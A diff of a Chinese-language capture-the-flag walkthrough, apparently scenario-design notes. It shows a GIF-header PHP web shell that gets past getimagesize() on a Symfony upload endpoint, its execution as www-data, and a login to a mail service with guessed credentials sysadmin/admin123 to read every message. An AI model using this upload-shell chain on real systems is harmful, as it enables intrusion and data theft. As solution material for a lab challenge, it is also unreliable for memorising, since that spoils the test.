@@ -14,18 +14,18 @@
 
 ### 1. 立足點：Case File Intake 上傳漏洞
 
-`?page=upload` 用 `getimagesize()` 擋非圖片檔，但沒有副檔名白名單、沒有重新命名，`.php` 一樣會被 php-fpm 執行。`getimagesize()` 只檢查檔頭，在合法 GIF 檔頭後面接 PHP payload 就能過檢查：
+`/intake`（Symfony 的 `IntakeController`）用 `getimagesize()` 擋非圖片檔，但沒有副檔名白名單、沒有重新命名（原檔名直接 `move()` 進 `public/uploads/`）；nginx 那段 `location ~ \.php$` 是從 v2 純 PHP 版原封不動搬過來的，docroot 底下任何 `.php` 都會交給 php-fpm 執行，`uploads/` 也不例外（Symfony 官方建議的設定只放行 `index.php`）。`getimagesize()` 只檢查檔頭，在合法 GIF 檔頭後面接 PHP payload 就能過檢查：
 
 ```bash
 printf 'GIF89a\x01\x00\x01\x00\x80\x00\x00\x00\x00\x00\x00\x00\x00\x00<?php system($_GET["c"]); ?>' > shell.php
-curl -F "file=@shell.php;type=image/gif" "http://TARGET:8080/?page=upload"
+curl -F "file=@shell.php;type=image/gif" "http://TARGET:8080/intake"
 curl "http://TARGET:8080/uploads/shell.php?c=id"
 # uid=33(www-data)
 ```
 
-**推理過程**：這個功能之所以值得測，是因為案件卡上（`?page=search`）Okafor/Wren/Farrow 三筆多了其他案件都沒有的 `Internal transfer ref` 欄位——這是玩家自己第一手看到的異常。首頁公告跟 upload 頁本身的文字都講「這是案件結案後唯一還能新增/補正文件的管道」，玩家想知道這三筆案件的原始資料能不能從這裡拿到更多，才會去測這個功能，不是單純「有上傳功能就測」。
+**推理過程**：這個功能之所以值得測，是因為案件卡上（`/cases`）Okafor/Wren/Farrow 三筆多了其他案件都沒有的 `Internal transfer ref` 欄位——這是玩家自己第一手看到的異常。首頁公告跟 upload 頁本身的文字都講「這是案件結案後唯一還能新增/補正文件的管道」，玩家想知道這三筆案件的原始資料能不能從這裡拿到更多，才會去測這個功能，不是單純「有上傳功能就測」。
 
-拿到 shell 後第一件事：`cat /var/backups/roster/reyes_scratch.txt`（不在 webroot 下，`?page=notes&file=` 的 `basename()` 限制碰不到，只有真的拿到程式碼執行才讀得到）——T. Reyes 自己把整個索引比對過一輪的私人筆記，確認**只有這 3 筆已結案案件帶 `transfer_ref`，其他全部是空的**，第一次得到「突破後才能確認」的故事事實。
+拿到 shell 後第一件事：`cat /var/backups/roster/reyes_scratch.txt`（不在 webroot 下，`/tickets/<file>` 的 `basename()` 限制碰不到，只有真的拿到程式碼執行才讀得到）——T. Reyes 自己把整個索引比對過一輪的私人筆記，確認**只有這 3 筆已結案案件帶 `transfer_ref`，其他全部是空的**，第一次得到「突破後才能確認」的故事事實。
 
 ### 2. 帳密推論：`sysadmin` / `admin123`
 
@@ -40,7 +40,8 @@ curl "http://TARGET:8080/uploads/shell.php?c=id"
 
 ```bash
 curl -c cookie.txt -X POST "http://TARGET:8025/login" --data "user=sysadmin&pass=admin123"
-curl -b cookie.txt "http://TARGET:8025/inbox"
+curl -b cookie.txt "http://TARGET:8025/inbox"        # 收件匣列表：寄件者/主旨/日期/摘要
+for i in $(seq 1 18); do curl -s -b cookie.txt "http://TARGET:8025/inbox/$i"; done   # 逐封讀全文
 ```
 
 沒有 `/debug` 環境變數洩漏可以抄捷徑，也沒有繞過登入直接讀信箱的路——讀信箱唯一的路就是上面推出來的密碼。
